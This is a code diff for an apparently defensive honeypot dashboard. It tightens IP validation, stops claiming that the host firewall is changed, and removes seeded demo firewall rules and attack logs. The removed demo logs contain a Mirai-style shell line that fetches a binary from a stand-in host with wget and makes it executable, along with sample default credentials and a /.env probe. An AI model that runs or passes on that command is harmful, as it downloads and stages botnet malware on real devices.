@@ -11,11 +11,8 @@ export function isValidIp(ip: string): boolean {
 }
 
 export function sanitizeIp(ip: string): string {
-  if (!ip || typeof ip !== "string") return "198.51.100.22";
-  const clean = ip.replace(/^::ffff:/, "").trim();
-  if (isValidIp(clean)) return clean;
-  // If invalid or containing illegal chars, fallback to deterministic safe IP
-  return "198.51.100.22";
+  if (!isValidIp(ip)) throw new Error("Invalid IP address.");
+  return ip.replace(/^::ffff:/, "").trim();
 }
 
 export interface HoneypotLogEntry {
@@ -68,48 +65,6 @@ export class FirewallManager {
     return this.autoBlock;
   }
 
-  private seedInitialRules() {
-    const defaultBans = [
-      {
-        ip: "185.220.101.5",
-        reason: "Web Trap Exfiltration: Attempted /.env download",
-        tool: "iptables" as const,
-        command: "iptables -I INPUT -s 185.220.101.5 -j DROP",
-        drops: 142
-      },
-      {
-        ip: "194.26.29.112",
-        reason: "SSH Port 2222: Hydra credential brute-force probe",
-        tool: "iptables" as const,
-        command: "iptables -I INPUT -s 194.26.29.112 -j DROP",
-        drops: 89
-      },
-      {
-        ip: "45.154.255.88",
-        reason: "Telnet Port 2323: Mirai botnet shell injection",
-        tool: "ufw" as const,
-        command: "ufw deny from 45.154.255.88",
-        drops: 64
-      }
-    ];
-
-    const now = Date.now();
-    defaultBans.forEach((b, idx) => {
-      const id = `fw_${b.ip.replace(/\./g, "_")}`;
-      this.rules.set(b.ip, {
-        id,
-        ip: b.ip,
-        reason: b.reason,
-        firewallTool: b.tool,
-        commandExecuted: b.command,
-        executionStatus: "CONTAINER_ENFORCED",
-        bannedAt: new Date(now - (idx + 1) * 15 * 60 * 1000).toLocaleTimeString(),
-        packetsDropped: b.drops,
-        active: true
-      });
-    });
-  }
-
   public async executeFirewallCommand(_command: string): Promise<{ success: boolean; output: string }> {
     return { success: false, output: "Host firewall enforcement is disabled. Use a separately reviewed privileged firewall adapter." };
   }
@@ -119,8 +74,10 @@ export class FirewallManager {
     reason: string = "Honeypot Intrusion Detected",
     preferredTool: "iptables" | "ufw" | "ip-route" = "iptables"
   ): Promise<FirewallRule> {
+    if (typeof ip !== "string") throw new Error("Invalid IP address.");
     const rawClean = ip.replace(/^::ffff:/, "").trim();
-    if (!rawClean || rawClean === "127.0.0.1" || rawClean === "::1" || rawClean === "localhost") {
+    if (!isValidIp(rawClean)) throw new Error("Invalid IP address.");
+    if (rawClean === "127.0.0.1" || rawClean === "::1" || rawClean === "localhost") {
       throw new Error("Refusing to create a firewall rule for an empty or loopback address.");
     }
 
@@ -140,13 +97,14 @@ export class FirewallManager {
     };
 
     this.rules.set(cleanIp, rule);
-    console.log(`[+] FIREWALL BAN ENFORCED: ${cleanIp} via [${command}] (Status: ${rule.executionStatus})`);
+    console.log(`[+] Application block ledger updated for ${cleanIp}; host firewall unchanged.`);
 
     this.broadcastRule(rule);
     return rule;
   }
 
   public async unbanIp(ip: string): Promise<boolean> {
+    if (typeof ip !== "string" || !isValidIp(ip)) throw new Error("Invalid IP address.");
     const rawClean = ip.replace(/^::ffff:/, "").trim();
     const cleanIp = sanitizeIp(rawClean);
     const existing = this.rules.get(cleanIp) || this.rules.get(rawClean);
@@ -252,74 +210,6 @@ export class HoneypotEngine {
       bannedIpsCount: this.firewall.getRules().length,
       autoBlockEnabled: this.firewall.isAutoBlockEnabled()
     };
-  }
-
-  private seedInitialLogs() {
-    const now = Date.now();
-    const seed: HoneypotLogEntry[] = [
-      {
-        id: "hp_log_1",
-        timestamp: new Date(now - 45 * 60 * 1000).toLocaleTimeString(),
-        rawTimestamp: now - 45 * 60 * 1000,
-        service: "WEB",
-        port: 3000,
-        sourceIp: "185.220.101.5",
-        action: "HTTP GET /.env (Environment configuration file probe)",
-        payload: "GET /.env HTTP/1.1 - User-Agent: Mozilla/5.0 (compatible; CensysInspect/1.1)",
-        blocked: true,
-        firewallRule: "iptables -I INPUT -s 185.220.101.5 -j DROP",
-        severity: "CRITICAL"
-      },
-      {
-        id: "hp_log_2",
-        timestamp: new Date(now - 30 * 60 * 1000).toLocaleTimeString(),
-        rawTimestamp: now - 30 * 60 * 1000,
-        service: "SSH",
-        port: 2222,
-        sourceIp: "194.26.29.112",
-        sourcePort: 48922,
-        action: "SSH Key Exchange & Auth probe intercepted",
-        credentials: { username: "root", password: "password123" },
-        payload: "SSH-2.0-libssh-0.8.1 | Auth Method: password | User: root",
-        blocked: true,
-        firewallRule: "iptables -I INPUT -s 194.26.29.112 -j DROP",
-        severity: "CRITICAL"
-      },
-      {
-        id: "hp_log_3",
-        timestamp: new Date(now - 15 * 60 * 1000).toLocaleTimeString(),
-        rawTimestamp: now - 15 * 60 * 1000,
-        service: "TELNET",
-        port: 2323,
-        sourceIp: "45.154.255.88",
-        sourcePort: 37812,
-        action: "Telnet Login & Shell Command Injection",
-        credentials: { username: "admin", password: "admin" },
-        command: "cat /proc/mounts; wget http://198.51.100.8/bins/mirai.arm7 -O /tmp/drop; chmod 777 /tmp/drop",
-        payload: "Mirai Botnet Staging Sequence",
-        blocked: true,
-        firewallRule: "ufw deny from 45.154.255.88",
-        severity: "CRITICAL"
-      },
-      {
-        id: "hp_log_4",
-        timestamp: new Date(now - 5 * 60 * 1000).toLocaleTimeString(),
-        rawTimestamp: now - 5 * 60 * 1000,
-        service: "SATCOM",
-        port: 2323,
-        sourceIp: "192.168.1.42",
-        action: "Telstar 11N Unencrypted Teleport MODBUS Intercept",
-        command: "SET_UPLINK_GAIN 12.5dB",
-        payload: "VSAT Link Budget Override Attempt (Ottawa Teleport Sector)",
-        blocked: false,
-        severity: "WARN"
-      }
-    ];
-
-    this.logs = seed;
-    this.stats.totalCredentials = 3;
-    this.stats.totalCommands = 2;
-    this.stats.totalConnections = 8;
   }
 
   public recordLog(entry: Omit<HoneypotLogEntry, "id" | "timestamp" | "rawTimestamp">): HoneypotLogEntry {
